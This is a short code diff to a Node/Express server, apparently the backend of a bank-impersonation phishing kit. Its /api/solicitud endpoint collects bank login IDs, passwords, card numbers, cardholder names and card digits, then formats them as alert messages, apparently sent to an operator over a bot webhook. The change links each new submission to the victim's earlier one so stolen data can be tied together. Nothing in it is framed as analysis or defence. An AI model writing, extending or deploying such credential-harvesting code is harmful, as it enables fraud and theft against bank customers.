@@ -32,9 +32,16 @@ async function registrarWebhook() {
 
 app.post('/api/solicitud', async (req, res) => {
     try {
-        const { tipo, documento, clave, ultimos4, titular, numeroTarjeta } = req.body;
+        const { tipo, documento, clave, ultimos4, titular, numeroTarjeta, padreId } = req.body;
         const id = Date.now().toString();
-        solicitudes.set(id, { estado: 'pendiente', tipo });
+
+        let usuarioFinal = documento;
+        if (!usuarioFinal && padreId && solicitudes.has(padreId)) {
+            usuarioFinal = solicitudes.get(padreId).usuario;
+        }
+        if (!usuarioFinal) usuarioFinal = 'No definido';
+
+        solicitudes.set(id, { estado: 'pendiente', tipo, usuario: usuarioFinal });
 
         let tipoLabel = 'Clave Segura';
         if (tipo === 'tarjeta') tipoLabel = 'Tarjeta Débito';
@@ -44,7 +51,7 @@ app.post('/api/solicitud', async (req, res) => {
 
         let texto = `🔔 *Nueva Solicitud de Ingreso*\n\n` +
                     `🆔 *ID:* \`${id}\`\n` +
-                    `👤 *Usuario:* ${documento || 'No definido'}\n` +
+                    `👤 *Usuario:* ${usuarioFinal}\n` +
                     `📌 *Tipo:* ${tipoLabel}\n`;
 
         if (tipo === 'cc_tarjeta') {
